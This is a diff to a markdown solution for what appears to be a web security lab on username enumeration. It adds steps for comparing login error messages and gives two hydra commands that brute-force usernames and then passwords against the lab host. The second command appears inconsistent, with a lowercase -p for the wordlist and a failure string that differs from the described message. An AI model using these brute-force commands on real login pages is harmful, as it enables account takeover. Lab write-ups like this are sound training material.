@@ -16,15 +16,21 @@
 
 - Solution
 
+    1. Browse to the *login* page and sumbit an invalid username and password.
 
+    2. Observe the page response and notice *"Invalid username"*.
     
-    1. 
+    3. 
         Find out the username.
         ```sh
         hydra -V -I -L usernames.txt -p meow uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=meow:Invalid username" 
         ```
 
-    2. 
+    4. Sumbit invalid password.
+
+    5. Observe the page response and notice *"Invalid password"*.
+
+    6. 
         Find out the password.
         ```sh
         hydra -V -I -l meow -p passwords.txt uuid.web-security-academy.net https-post-form "/login:username=meow&password=^PASS^:Incorrect password" 
